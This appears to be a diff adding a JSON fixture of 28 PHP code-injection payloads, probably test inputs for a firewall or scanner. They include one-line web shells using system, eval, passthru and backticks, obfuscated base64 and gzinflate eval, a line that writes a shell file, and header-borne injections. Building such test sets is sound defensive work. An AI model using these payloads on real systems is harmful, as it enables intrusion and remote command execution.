@@ -1,0 +1,197 @@
+[
+ {
+  "id": "php_code-001",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "<?php system($_GET['c']); ?>"
+ },
+ {
+  "id": "php_code-002",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "<?php eval($_POST['x']);"
+ },
+ {
+  "id": "php_code-003",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "<?= `$_GET[0]` ?>"
+ },
+ {
+  "id": "php_code-004",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "eval($_POST['x'])"
+ },
+ {
+  "id": "php_code-005",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "eval(base64_decode('ZWNobyAxOw=='))"
+ },
+ {
+  "id": "php_code-006",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "assert($_REQUEST['a'])"
+ },
+ {
+  "id": "php_code-007",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "system('id')"
+ },
+ {
+  "id": "php_code-008",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "passthru($_GET['c'])"
+ },
+ {
+  "id": "php_code-009",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "shell_exec('ls -la')"
+ },
+ {
+  "id": "php_code-010",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "exec($_GET['cmd'])"
+ },
+ {
+  "id": "php_code-011",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "popen('id','r')"
+ },
+ {
+  "id": "php_code-012",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "proc_open('id',$d,$p)"
+ },
+ {
+  "id": "php_code-013",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "call_user_func($_GET['f'],$_GET['a'])"
+ },
+ {
+  "id": "php_code-014",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "array_map($_GET['f'],array($_GET['a']))"
+ },
+ {
+  "id": "php_code-015",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "usort($a,$_GET['f'])"
+ },
+ {
+  "id": "php_code-016",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "preg_replace('/x/e',$_GET['c'],'x')"
+ },
+ {
+  "id": "php_code-017",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "create_function('',$_POST[1])"
+ },
+ {
+  "id": "php_code-018",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "file_put_contents('s.php','<?php eval($_POST[1]);')"
+ },
+ {
+  "id": "php_code-019",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "-d allow_url_include=on -d auto_prepend_file=php://input"
+ },
+ {
+  "id": "php_code-020",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%3C%3Fphp%20phpinfo()%3B%3F%3E"
+ },
+ {
+  "id": "php_code-021",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "<?php\nsystem($_GET[0]);"
+ },
+ {
+  "id": "php_code-022",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "eval ( gzinflate ( base64_decode ( 'x' ) ) )"
+ },
+ {
+  "id": "php_code-023",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "assert(stripslashes($_GET[1]))"
+ },
+ {
+  "id": "php_code-024",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "system($_SERVER['HTTP_X'])"
+ },
+ {
+  "id": "php_code-025",
+  "module": "php_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "pcntl_exec('/bin/sh')"
+ },
+ {
+  "id": "php_code-026",
+  "module": "php_code",
+  "kind": "body",
+  "value": "<?php @eval($_POST[1]);?>"
+ },
+ {
+  "id": "php_code-027",
+  "module": "php_code",
+  "kind": "json",
+  "value": "{\"code\":\"<?php system($_GET[0]);\"}"
+ },
+ {
+  "id": "php_code-028",
+  "module": "php_code",
+  "kind": "header",
+  "name": "user-agent",
+  "value": "<?php system($_GET[0]);?>"
+ }
+]
